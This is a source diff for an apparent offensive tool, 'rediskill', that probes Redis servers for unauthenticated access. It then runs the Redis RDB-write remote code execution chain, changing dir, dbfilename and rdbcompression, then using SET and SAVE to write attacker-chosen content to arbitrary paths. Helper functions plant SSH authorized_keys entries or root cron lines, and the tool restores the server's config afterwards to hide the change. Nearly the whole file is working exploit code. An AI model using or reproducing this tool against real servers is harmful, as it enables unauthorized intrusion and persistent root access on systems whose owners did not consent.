@@ -1,0 +1,496 @@
+namespace rediskill;
+
+/// The key whose value holds the injected line while `SAVE` runs.
+pub const PAYLOAD_KEY: str = "rediskill:payload"
+
+/// Result of a successful unauthenticated probe (PING + INFO server + CONFIG GET).
+pub struct RedisInfo {
+    version: str,
+    redis_mode: str,
+    os: str,
+    arch_bits: str,
+    process_id: str,
+    tcp_port: str,
+    run_id: str,
+    executable: str,
+    config_file: str,
+    dir: str,
+    dbfilename: str,
+    protected_configs: str,
+}
+
+/// Outcome of a completed exploit: what was written, as what, and that config was restored.
+pub struct ExploitReport {
+    host: str,
+    port: u16,
+    key: str,
+    target_dir: str,
+    target_file: str,
+    target_path: str,
+    payload_len: u64,
+    previous_dir: str,
+    previous_dbfilename: str,
+    previous_rdbcompression: str,
+    restored: bool,
+    key_deleted: bool,
+    steps: Vec<str>,
+}
+
+/// Failure surface of the high-level Redis operations and the RCE chain.
+pub enum ExploitError {
+    Connection { detail: str },
+    Command { step: str, detail: str },
+    Payload { detail: str },
+    Restore { detail: str },
+}
+
+impl std.Show for ExploitError {
+    fn show(x: Self, mut s: str) {
+        match x {
+            ExploitError.Connection { detail } => {
+                s.push("connection failed: ")
+                s.push(detail)
+            },
+            ExploitError.Command { step, detail } => {
+                s.push(step)
+                s.push(" failed: ")
+                s.push(detail)
+            },
+            ExploitError.Payload { detail } => {
+                s.push("bad payload: ")
+                s.push(detail)
+            },
+            ExploitError.Restore { detail } => {
+                s.push("config restore failed: ")
+                s.push(detail)
+            },
+        }
+    }
+}
+
+/// Splits an absolute target file path into `(directory, basename)`.
+/// `"/var/spool/cron/crontabs/root"` -> `("/var/spool/cron/crontabs", "root")`;
+/// `"/authorized_keys"` -> `("/", "authorized_keys")`. Rejects relative paths, trailing
+/// slashes, `"."`, `".."`, empty names, and any path containing CR, LF or NUL.
+pub fn split_target_path(path: str) -> Option<(str, str)> {
+    if !path.starts_with("/") {
+        return .None
+    }
+    let last: Option<u64> = .None
+    for i in 0..path.len() {
+        let c = path.byte(i)
+        if c == 0u8 || c == 10u8 || c == 13u8 {
+            return .None
+        }
+        if c == 47u8 {
+            last = .Some(i)
+        }
+    }
+    let .Some(slash) = last else { return .None }
+    let name_len = path.len() - slash - 1u64
+    if name_len == 0u64 {
+        return .None
+    }
+    let name = path[slash + 1u64..].clone()
+    if name == "." || name == ".." {
+        return .None
+    }
+    let dir = if slash == 0u64 {
+        "/".clone()
+    } else {
+        path[0..slash].clone()
+    }
+    .Some((dir, name))
+}
+
+/// Parses `key:value` lines (INFO output); `#` comment lines and blanks are skipped.
+pub fn parse_info_fields(text: str) -> Vec<(str, str)> {
+    let out = Vec.new<(str, str)>()
+    for line in text.lines() {
+        let t = line.trim()
+        if t.len() == 0u64 || t.starts_with("#") {
+            continue
+        }
+        let colon: Option<u64> = try { .Some(t.find(":")?) } catch { std.NotFound { .. } => .None }
+        if colon is .Some(i) {
+            let k = t[0..i].trim().clone()
+            let v = t[i + 1u64..].trim().clone()
+            out.push((k, v))
+        }
+    }
+    out
+}
+
+/// First field named `name` in a parsed INFO key/value list, or `""`.
+pub fn info_field(fields: Vec<(str, str)>, name: str) -> str {
+    for kv in fields {
+        if kv.0 == name {
+            return kv.1.clone()
+        }
+    }
+    "".clone()
+}
+
+/// Extracts the value from a RESP2 `CONFIG GET` reply (`*2\r\n$<name>...$<value>...`, or a
+/// bare bulk string from very old servers). Returns `None` on error/nil/unexpected shapes.
+pub fn config_get_value(v: RespValue) -> Option<str> {
+    match v {
+        .Array(.Some(items)) => {
+            if items.len() < 2u64 {
+                return .None
+            }
+            match items[1u64].clone() {
+                .Simple(s) => .Some(s),
+                .Bulk(.Some(b)) => bytes_to_text(b),
+                _ => .None,
+            }
+        },
+        .Bulk(.Some(b)) => bytes_to_text(b),
+        _ => .None,
+    }
+}
+
+priv fn probe_config(mut c: RedisConn, name: str) -> str needs { std.sys.Net } {
+    let v: Option<RespValue> = try { .Some(c.command(["CONFIG", "GET", name.clone()])?) } catch { _ => .None }
+    match v {
+        .Some(reply) => config_get_value(reply) ?? "",
+        .None => "".clone(),
+    }
+}
+
+fn probe_on(mut c: RedisConn) -> Option<RedisInfo> needs { std.sys.Net } {
+    let pong: Option<RespValue> = try { .Some(c.command(["PING"])?) } catch { _ => .None }
+    match pong {
+        .Some(RespValue.Simple(s)) if s == "PONG" => (),
+        _ => return .None,
+    }
+    let info_reply: Option<RespValue> = try { .Some(c.command(["INFO", "server"])?) } catch { _ => .None }
+    let info_text: Option<str> = match info_reply {
+        .Some(reply) => match reply {
+            .Bulk(.Some(b)) => bytes_to_text(b),
+            _ => .None,
+        },
+        .None => .None,
+    }
+    let .Some(text) = info_text else { return .None }
+    let fields = parse_info_fields(text)
+    let dir = probe_config(mut c, "dir")
+    let dbfilename = probe_config(mut c, "dbfilename")
+    let protected_configs = probe_config(mut c, "enable-protected-configs")
+    .Some(RedisInfo {
+        version: info_field(fields, "redis_version"),
+        redis_mode: info_field(fields, "redis_mode"),
+        os: info_field(fields, "os"),
+        arch_bits: info_field(fields, "arch_bits"),
+        process_id: info_field(fields, "process_id"),
+        tcp_port: info_field(fields, "tcp_port"),
+        run_id: info_field(fields, "run_id"),
+        executable: info_field(fields, "executable"),
+        config_file: info_field(fields, "config_file"),
+        dir,
+        dbfilename,
+        protected_configs,
+    })
+}
+
+/// Probes `host:port`: returns `Some(RedisInfo)` only when the server answers `PING` with
+/// `PONG` without authentication and returns `INFO server`. Returns `None` on refused
+/// connections, timeouts, `NOAUTH`/`NOPERM` errors, or non-RESP peers.
+pub fn probe(host: str, port: u16) -> Option<RedisInfo> needs { std.sys.Net, std.sys.Dns } {
+    let c: RedisConn = try { RedisConn.connect(host, port)? } catch { _ => return .None }
+    let info = probe_on(mut c)
+    c.close()
+    info
+}
+
+/// Sends `PING` and returns the reply text (`"PONG"`) or an error string.
+pub fn ping(host: str, port: u16) -> Result<str, RedisError> needs { std.sys.Net, std.sys.Dns } {
+    try {
+        let c = RedisConn.connect(host, port)?
+        let outcome: Result<RespValue, RedisError> = try { c.command(["PING"])? }
+        c.close()
+        let reply = outcome?
+        match reply {
+            .Simple(s) => s.clone(),
+            .Error(s) => fail RedisError.Reply { command: "PING".clone(), detail: s.clone() },
+            _ => fail RedisError.Protocol { detail: "unexpected PING reply".clone() },
+        }
+    }
+}
+
+priv fn run_expect_simple(mut c: RedisConn, parts: [str], expected: str, step: str) -> () needs { std.sys.Net } fails { ExploitError } {
+    let v: RespValue = try { c.command(parts)? } catch {
+        e => fail ExploitError.Command { step: step.clone(), detail: "$e" },
+    }
+    match v {
+        .Simple(s) if s == expected => (),
+        .Simple(s) => fail ExploitError.Command { step: step.clone(), detail: "expected +$expected, got +$s" },
+        .Error(s) => fail ExploitError.Command { step: step.clone(), detail: "server replied -$s" },
+        _ => fail ExploitError.Command { step: step.clone(), detail: "expected +$expected, got a different reply type" },
+    }
+}
+
+fn attempt_simple(mut c: RedisConn, parts: [str], expected: str, step: str) -> Option<str> needs { std.sys.Net } {
+    try {
+        run_expect_simple(mut c, parts, expected, step)?
+        Option.None
+    } catch {
+        e => Option.Some("$e"),
+    }
+}
+
+fn attempt_config_set(mut c: RedisConn, name: str, value: str) -> Option<str> needs { std.sys.Net } {
+    let v: Option<RespValue> = try {
+        .Some(c.command(["CONFIG", "SET", name.clone(), value.clone()])?)
+    } catch {
+        e => return .Some("$e"),
+    }
+    match v {
+        .Some(.Simple(s)) if s == "OK" => .None,
+        .Some(.Simple(s)) => .Some("expected +OK, got +$s"),
+        .Some(.Error(s)) => .Some("server replied -$s"),
+        .Some(_) => .Some("expected +OK, got a different reply type".clone()),
+        .None => .Some("request failed".clone()),
+    }
+}
+
+fn attempt_config_get(mut c: RedisConn, name: str) -> str needs { std.sys.Net } fails { ExploitError } {
+    let step = "CONFIG GET $name"
+    let v: RespValue = try { c.command(["CONFIG", "GET", name.clone()])? } catch {
+        e => fail ExploitError.Command { step: step.clone(), detail: "$e" },
+    }
+    match config_get_value(v.clone()) {
+        .Some(value) if value.len() > 0u64 => value,
+        .Some(_) => fail ExploitError.Command { step: step.clone(), detail: "empty value (parameter unsupported?)".clone() },
+        .None => {
+            let detail = reply_error_text(v) ?? "unexpected reply or missing value"
+            fail ExploitError.Command { step: step.clone(), detail }
+        },
+    }
+}
+
+fn attempt_del(mut c: RedisConn, key: str) -> bool needs { std.sys.Net } {
+    try {
+        let v = c.command(["DEL", key.clone()])?
+        match v {
+            .Integer(n) => n >= 0i64,
+            _ => false,
+        }
+    } catch {
+        _ => false,
+    }
+}
+
+/// Restores `dir`, `dbfilename` and `rdbcompression` to their pre-exploit values. Every
+/// parameter is attempted even if an earlier one fails (so a refused `dir` cannot leave
+/// `rdbcompression` behind at `no`). Returns the first failure detail, or `None` when all
+/// three `CONFIG SET` calls answered `+OK`.
+fn try_restore(mut c: RedisConn, prev_dir: str, prev_dbfilename: str, prev_rdbcompression: str) -> Option<str> needs { std.sys.Net } {
+    let first: Option<str> = .None
+    let dir_err = attempt_config_set(mut c, "dir", prev_dir)
+    if dir_err is .Some(d) {
+        first = .Some("restore dir $prev_dir: $d")
+    }
+    let fn_err = attempt_config_set(mut c, "dbfilename", prev_dbfilename)
+    if fn_err is .Some(d) {
+        if first.is_none() {
+            first = .Some("restore dbfilename $prev_dbfilename: $d")
+        }
+    }
+    let comp_err = attempt_config_set(mut c, "rdbcompression", prev_rdbcompression)
+    if comp_err is .Some(d) {
+        if first.is_none() {
+            first = .Some("restore rdbcompression $prev_rdbcompression: $d")
+        }
+    }
+    first
+}
+
+fn restore_best_effort(mut c: RedisConn, prev_dir: str, prev_dbfilename: str, prev_rdbcompression: str) needs { std.sys.Net } {
+    match try_restore(mut c, prev_dir, prev_dbfilename, prev_rdbcompression) {
+        .Some(_) => (),
+        .None => (),
+    }
+}
+
+fn exploit_connected(
+    mut c: RedisConn,
+    host: str,
+    port: u16,
+    target_dir: str,
+    target_file: str,
+    target_path: str,
+    payload_bytes: [u8],
+) -> ExploitReport needs { std.sys.Net } fails { ExploitError } {
+    let steps = Vec.new<str>()
+    run_expect_simple(mut c, ["PING"], "PONG", "PING")?
+    steps.push("PING -> PONG".clone())
+
+    let prev_dir = attempt_config_get(mut c, "dir")?
+    let prev_dbfilename = attempt_config_get(mut c, "dbfilename")?
+    let prev_rdbcompression = attempt_config_get(mut c, "rdbcompression")?
+    steps.push("CONFIG GET dir -> $prev_dir".clone())
+    steps.push("CONFIG GET dbfilename -> $prev_dbfilename".clone())
+    steps.push("CONFIG GET rdbcompression -> $prev_rdbcompression".clone())
+
+    // dir and dbfilename are attempted first so a Redis 7 server with protected configs
+    // disabled is refused before anything on the server changes.
+    let dir_err = attempt_config_set(mut c, "dir", target_dir)
+    if dir_err is .Some(detail) {
+        restore_best_effort(mut c, prev_dir, prev_dbfilename, prev_rdbcompression)
+        fail ExploitError.Command { step: "CONFIG SET dir".clone(), detail }
+    }
+    steps.push("CONFIG SET dir $target_dir -> OK".clone())
+
+    let fn_err = attempt_config_set(mut c, "dbfilename", target_file)
+    if fn_err is .Some(detail) {
+        restore_best_effort(mut c, prev_dir, prev_dbfilename, prev_rdbcompression)
+        fail ExploitError.Command { step: "CONFIG SET dbfilename".clone(), detail }
+    }
+    steps.push("CONFIG SET dbfilename $target_file -> OK".clone())
+
+    // LZF compression of the SET value (values > 20 bytes that compress by >= 4 bytes) would
+    // hide the injected line inside an RDB_ENC_LZF string and break the whole chain.
+    let comp_err = attempt_config_set(mut c, "rdbcompression", "no")
+    if comp_err is .Some(detail) {
+        restore_best_effort(mut c, prev_dir, prev_dbfilename, prev_rdbcompression)
+        fail ExploitError.Command { step: "CONFIG SET rdbcompression".clone(), detail }
+    }
+    steps.push("CONFIG SET rdbcompression no -> OK".clone())
+
+    let set_err: Option<str> = try {
+        let v = c.set_raw(PAYLOAD_KEY, payload_bytes)?
+        match v {
+            .Simple(s) if s == "OK" => .None,
+            .Simple(s) => .Some("expected +OK, got +$s"),
+            .Error(s) => .Some(s.clone()),
+            _ => .Some("expected +OK, got a different reply type".clone()),
+        }
+    } catch {
+        e => .Some("$e"),
+    }
+    if set_err is .Some(detail) {
+        restore_best_effort(mut c, prev_dir, prev_dbfilename, prev_rdbcompression)
+        fail ExploitError.Command { step: "SET $PAYLOAD_KEY".clone(), detail }
+    }
+    steps.push("SET $PAYLOAD_KEY (${payload_bytes.len()} bytes) -> OK".clone())
+
+    let save_err = attempt_simple(mut c, ["SAVE"], "OK", "SAVE")
+    if save_err is .Some(detail) {
+        restore_best_effort(mut c, prev_dir, prev_dbfilename, prev_rdbcompression)
+        fail ExploitError.Command { step: "SAVE".clone(), detail }
+    }
+    steps.push("SAVE -> OK ($target_path written)".clone())
+
+    let restore_err = try_restore(mut c, prev_dir.clone(), prev_dbfilename.clone(), prev_rdbcompression.clone())
+    if restore_err is .Some(detail) {
+        fail ExploitError.Restore { detail }
+    }
+    steps.push("CONFIG SET dir $prev_dir -> OK".clone())
+    steps.push("CONFIG SET dbfilename $prev_dbfilename -> OK".clone())
+    steps.push("CONFIG SET rdbcompression $prev_rdbcompression -> OK".clone())
+
+    let deleted = attempt_del(mut c, PAYLOAD_KEY)
+    if deleted {
+        steps.push("DEL $PAYLOAD_KEY -> removed staged key".clone())
+    } else {
+        steps.push("DEL $PAYLOAD_KEY -> skipped or failed (file already written)".clone())
+    }
+
+    ExploitReport {
+        host: host.clone(),
+        port,
+        key: PAYLOAD_KEY.clone(),
+        target_dir: target_dir.clone(),
+        target_file: target_file.clone(),
+        target_path: target_path.clone(),
+        payload_len: payload_bytes.len(),
+        previous_dir: prev_dir,
+        previous_dbfilename: prev_dbfilename,
+        previous_rdbcompression: prev_rdbcompression,
+        restored: true,
+        key_deleted: deleted,
+        steps,
+    }
+}
+
+fn exploit_inner(
+    host: str,
+    port: u16,
+    payload_path: str,
+    payload_bytes: [u8],
+) -> ExploitReport needs { std.sys.Net, std.sys.Dns } fails { ExploitError } {
+    if payload_bytes.len() == 0u64 {
+        fail ExploitError.Payload { detail: "payload_bytes must not be empty".clone() }
+    }
+    let (target_dir, target_file) = match split_target_path(payload_path) {
+        .Some(parts) => parts,
+        .None => fail ExploitError.Payload { detail: "payload_path must be an absolute file path below a directory: $payload_path" },
+    }
+    let c: RedisConn = try { RedisConn.connect(host, port)? } catch {
+        e => fail ExploitError.Connection { detail: "$e" },
+    }
+    let outcome: Result<ExploitReport, ExploitError> = try exploit_connected(
+        mut c, host, port, target_dir, target_file, payload_path, payload_bytes,
+    )
+    c.close()
+    match outcome {
+        .Ok { value } => value.clone(),
+        .Err { error } => fail error.clone(),
+    }
+}
+
+/// Classic Redis RDB-write RCE chain, one target file:
+///   PING -> CONFIG GET dir/dbfilename/rdbcompression ->
+///   CONFIG SET dir <parent> -> CONFIG SET dbfilename <basename> ->
+///   CONFIG SET rdbcompression no -> SET rediskill:payload <payload_bytes> ->
+///   SAVE -> restore dir/dbfilename/rdbcompression -> DEL rediskill:payload
+///
+/// `payload_path` is the remote absolute path to write; `payload_bytes` is the raw value
+/// stored via SET (use `rdb_ssh_payload` / `rdb_cron_payload` to wrap a line for the RDB
+/// junk). `rdbcompression` is turned off for the write so the value lands verbatim in the
+/// RDB instead of an LZF-compressed string. The pre-existing `dir`, `dbfilename` and
+/// `rdbcompression` are restored on both success and failure.
+/// Returns `Ok(ExploitReport)`/`Err(ExploitError)` as a Blood `Result`.
+pub fn exploit(
+    host: str,
+    port: u16,
+    payload_path: str,
+    payload_bytes: [u8],
+) -> Result<ExploitReport, ExploitError> needs { std.sys.Net, std.sys.Dns } {
+    try exploit_inner(host, port, payload_path, payload_bytes)
+}
+
+/// Writes an OpenSSH `authorized_keys` file at `authorized_keys_path` containing
+/// `pubkey_line` (one line, e.g. "ssh-ed25519 AAAA... root@box") via the RDB chain.
+pub fn exploit_authorized_keys(
+    host: str,
+    port: u16,
+    authorized_keys_path: str,
+    pubkey_line: str,
+) -> Result<ExploitReport, ExploitError> needs { std.sys.Net, std.sys.Dns } {
+    try {
+        let .Some(line) = clean_payload_line(pubkey_line) else {
+            fail ExploitError.Payload { detail: "pubkey_line must be one non-empty line without CR/LF/NUL".clone() }
+        }
+        let payload = rdb_ssh_payload(line)
+        exploit_inner(host, port, authorized_keys_path, payload)?
+    }
+}
+
+/// Writes a crontab / cron.d file at `cron_path` containing `cron_line` (one line, e.g.
+/// "* * * * * root /bin/sh -c ..." for cron.d or "* * * * * /bin/sh -c ..." for a user spool).
+pub fn exploit_cron(
+    host: str,
+    port: u16,
+    cron_path: str,
+    cron_line: str,
+) -> Result<ExploitReport, ExploitError> needs { std.sys.Net, std.sys.Dns } {
+    try {
+        let .Some(line) = clean_payload_line(cron_line) else {
+            fail ExploitError.Payload { detail: "cron_line must be one non-empty line without CR/LF/NUL".clone() }
+        }
+        let payload = rdb_cron_payload(line)
+        exploit_inner(host, port, cron_path, payload)?
+    }
+}
